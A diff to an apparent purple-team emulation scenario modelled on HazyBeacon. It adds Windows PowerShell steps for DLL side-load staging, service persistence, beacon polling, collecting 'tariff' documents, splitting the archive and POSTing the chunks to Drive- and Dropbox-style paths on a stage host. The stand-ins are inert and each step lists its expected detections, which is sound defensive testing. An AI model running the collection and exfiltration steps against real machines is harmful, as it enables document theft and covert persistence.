@@ -70,6 +70,18 @@ sha256sum "$ASM/mscorsvw" "$ASM/libmscorsvc.so"
 echo 'report sha256 of HazyBeacon mscorsvc.dll: 4931df8650521cfd686782919bda0f376475f9fc5f1fee9d7cf3a4e0d9c73e30'
 ```
 
+**windows**
+
+```bash
+$asm = 'C:\ProgramData\cortexsim-mp026\assembly'
+New-Item -ItemType Directory -Force -Path $asm | Out-Null
+$ngen = Join-Path $env:WINDIR 'Microsoft.NET\Framework64\v4.0.30319\mscorsvw.exe'
+Copy-Item -Path $ngen -Destination (Join-Path $asm 'mscorsvw.exe') -Force
+Set-Content -Path (Join-Path $asm 'mscorsvc.dll') -Value 'cortexsim-mp026 inert side-load stand-in, not a PE' -Encoding ASCII
+Get-FileHash -Algorithm SHA256 -Path (Join-Path $asm 'mscorsvc.dll'), (Join-Path $asm 'mscorsvw.exe') | Format-Table -AutoSize
+Write-Output 'report sha256 of HazyBeacon mscorsvc.dll: 4931df8650521cfd686782919bda0f376475f9fc5f1fee9d7cf3a4e0d9c73e30'
+```
+
 </details>
 
 | Expected detection | Plane | Type | Card |
@@ -108,6 +120,14 @@ if command -v systemctl >/dev/null 2>&1; then systemctl daemon-reload || true; f
 cat /etc/systemd/system/msdnetsvc.service
 ```
 
+**windows**
+
+```bash
+$bin = 'C:\ProgramData\cortexsim-mp026\assembly\mscorsvw.exe'
+if (-not (Get-Service -Name msdnetsvc -ErrorAction SilentlyContinue)) { sc.exe create msdnetsvc binPath= "$bin" start= demand DisplayName= msdnetsvc }
+sc.exe qc msdnetsvc
+```
+
 </details>
 
 | Expected detection | Plane | Type | Card |
@@ -141,6 +161,19 @@ for i in 1 2 3 4; do
   sleep 3
 done
 cat "$LOG"
+```
+
+**windows**
+
+```bash
+$stage = if ($env:STAGE_HOST) { $env:STAGE_HOST } else { '127.0.0.1' }
+$log = 'C:\ProgramData\cortexsim-mp026\beacon.log'
+foreach ($i in 1..4) {
+  try { $code = (Invoke-WebRequest -UseBasicParsing -TimeoutSec 5 -Uri "http://${stage}:8080/" -Method Get).StatusCode } catch { $code = 'no-listener' }
+  Add-Content -Path $log -Value "$(Get-Date -Format o) poll $i host=$env:COMPUTERNAME status=$code"
+  Start-Sleep -Seconds 3
+}
+Get-Content -Path $log
 ```
 
 </details>
@@ -316,6 +349,17 @@ done
 ls -l "$DROP"
 ```
 
+**windows**
+
+```bash
+$drop = 'C:\ProgramData\cortexsim-mp026\tools'
+New-Item -ItemType Directory -Force -Path $drop | Out-Null
+foreach ($n in 'igfx.exe','GoogleGet.exe','google.exe','GoogleDrive.exe','GoogleDriveUpload.exe','Dropbox.exe') {
+  Set-Content -Path (Join-Path $drop $n) -Value "cortexsim-mp026 inert stand-in for $n, not a PE" -Encoding ASCII
+}
+Get-ChildItem -Path $drop | Select-Object Name, Length, LastWriteTime | Format-Table -AutoSize
+```
+
 </details>
 
 | Expected detection | Plane | Type | Card |
@@ -365,6 +409,29 @@ split -b 1k -d -a 3 "$STG/$(hostname -s).tgz" "$STG/$(hostname -s).tgz."
 ls -l "$STG"
 ```
 
+**windows**
+
+```bash
+$lab = 'C:\ProgramData\cortexsim-mp026'
+$docs = Join-Path $lab 'docs'
+$stg = Join-Path $lab 'stage'
+New-Item -ItemType Directory -Force -Path $docs, $stg | Out-Null
+foreach ($d in @{ 'draft-letter-on-tariff-measures.txt' = 'CORTEXSIM DECOY draft letter on tariff measures'; 'trade-dispute-briefing.txt' = 'CORTEXSIM DECOY trade dispute tariff briefing' }.GetEnumerator()) {
+  Set-Content -Path (Join-Path $docs $d.Key) -Value ($d.Value + ' ' + (-join ((1..6000) | ForEach-Object { [char](Get-Random -Minimum 33 -Maximum 127) })))
+}
+Set-Content -Path (Join-Path $docs 'canteen-menu.txt') -Value 'CORTEXSIM DECOY unrelated document'
+$since = (Get-Date).AddDays(-30)
+$hits = Get-ChildItem -Path $docs -Recurse -File -Include *.txt, *.docx, *.pdf | Where-Object { $_.LastWriteTime -ge $since } | Select-String -Pattern 'tariff' -List
+$zip = Join-Path $stg "$env:COMPUTERNAME.zip"
+Compress-Archive -Path $hits.Path -DestinationPath $zip -Force
+$sevenZip = Get-Command 7z.exe -ErrorAction SilentlyContinue
+if ($sevenZip) { & $sevenZip.Source a -v1k "$zip.7z" $zip | Out-Null } else {
+  $bytes = [IO.File]::ReadAllBytes($zip); $n = 1
+  for ($o = 0; $o -lt $bytes.Length; $o += 1024) { $len = [Math]::Min(1024, $bytes.Length - $o); [IO.File]::WriteAllBytes(('{0}.{1:D3}' -f $zip, $n), $bytes[$o..($o + $len - 1)]); $n++ }
+}
+Get-ChildItem -Path $stg | Select-Object Name, Length | Format-Table -AutoSize
+```
+
 </details>
 
 | Expected detection | Plane | Type | Card |
@@ -403,6 +470,21 @@ done
 cat "$LOG"
 ```
 
+**windows**
+
+```bash
+$stage = if ($env:STAGE_HOST) { $env:STAGE_HOST } else { '127.0.0.1' }
+$stg = 'C:\ProgramData\cortexsim-mp026\stage'
+$log = 'C:\ProgramData\cortexsim-mp026\exfil.log'
+foreach ($part in Get-ChildItem -Path $stg -File | Where-Object { $_.Name -match '\.(\d{3}|7z\.\d{3})$' }) {
+  foreach ($path in '/upload/drive/v3/files?uploadType=media', '/2/files/upload') {
+    try { $code = (Invoke-WebRequest -UseBasicParsing -TimeoutSec 5 -Method Post -Uri "http://${stage}:8080$path" -InFile $part.FullName -ContentType 'application/octet-stream').StatusCode } catch { $code = 'no-listener' }
+    Add-Content -Path $log -Value "$(Get-Date -Format o) $($part.Name) -> $path status=$code"
+  }
+}
+Get-Content -Path $log
+```
+
 </details>
 
 | Expected detection | Plane | Type | Card |
@@ -417,6 +499,13 @@ cat "$LOG"
 $lab = 'C:\ProgramData\cortexsim-mp026'
 Get-ChildItem -Path (Join-Path $lab 'stage'), (Join-Path $lab 'tools') -File -ErrorAction SilentlyContinue | Remove-Item -Force
 Get-ChildItem -Path $lab -Recurse -File | Select-Object FullName | Format-Table -AutoSize
+# A pull run never executes scenario cleanup, so the chain's own
+# persistence and lab directory go here, at the end of its last Windows
+# step. The service is deleted only when it is the one step-02 created
+# (its binPath is under the lab directory).
+Get-CimInstance -ClassName Win32_Service -Filter "Name='msdnetsvc'" -ErrorAction SilentlyContinue | Where-Object PathName -Like '*cortexsim-mp026*' | Invoke-CimMethod -MethodName Delete | Out-Null
+Remove-Item -Recurse -Force -ErrorAction SilentlyContinue -Path $lab
+Write-Output 'cortexsim-mp-026-windows-residue-removed'
 ```
 
 <details><summary>Per-OS variants</summary>
@@ -427,6 +516,21 @@ Get-ChildItem -Path $lab -Recurse -File | Select-Object FullName | Format-Table 
 LAB=/var/tmp/.cortexsim-mp026
 find "$LAB/stage" "$LAB/tools" -type f -delete
 find "$LAB" -type f
+```
+
+**windows**
+
+```bash
+$lab = 'C:\ProgramData\cortexsim-mp026'
+Get-ChildItem -Path (Join-Path $lab 'stage'), (Join-Path $lab 'tools') -File -ErrorAction SilentlyContinue | Remove-Item -Force
+Get-ChildItem -Path $lab -Recurse -File | Select-Object FullName | Format-Table -AutoSize
+# A pull run never executes scenario cleanup, so the chain's own
+# persistence and lab directory go here, at the end of its last Windows
+# step. The service is deleted only when it is the one step-02 created
+# (its binPath is under the lab directory).
+Get-CimInstance -ClassName Win32_Service -Filter "Name='msdnetsvc'" -ErrorAction SilentlyContinue | Where-Object PathName -Like '*cortexsim-mp026*' | Invoke-CimMethod -MethodName Delete | Out-Null
+Remove-Item -Recurse -Force -ErrorAction SilentlyContinue -Path $lab
+Write-Output 'cortexsim-mp-026-windows-residue-removed'
 ```
 
 </details>
@@ -449,9 +553,10 @@ find "$LAB" -type f
 ## Cleanup
 
 ```bash
-command -v pwsh >/dev/null 2>&1 && pwsh -NoProfile -Command 'if (sc.exe qc msdnetsvc 2>$null | Select-String -Quiet -SimpleMatch cortexsim-mp026) { sc.exe delete msdnetsvc }; Remove-Item -Recurse -Force -Path '\''C:\ProgramData\cortexsim-mp026'\'' -ErrorAction SilentlyContinue' || true
 if grep -qs cortexsim-mp026 /etc/systemd/system/msdnetsvc.service; then rm -f /etc/systemd/system/msdnetsvc.service; command -v systemctl >/dev/null 2>&1 && systemctl daemon-reload; fi; true
 rm -f /tmp/mp-026-beacon.yml /tmp/mp-026-threat.yml && rm -rf /var/tmp/.cortexsim-mp026
+Get-CimInstance -ClassName Win32_Service -Filter "Name='msdnetsvc'" -ErrorAction SilentlyContinue | Where-Object PathName -Like '*cortexsim-mp026*' | Invoke-CimMethod -MethodName Delete
+Remove-Item -Recurse -Force -ErrorAction SilentlyContinue -Path 'C:\ProgramData\cortexsim-mp026'
 ```
 
 ---
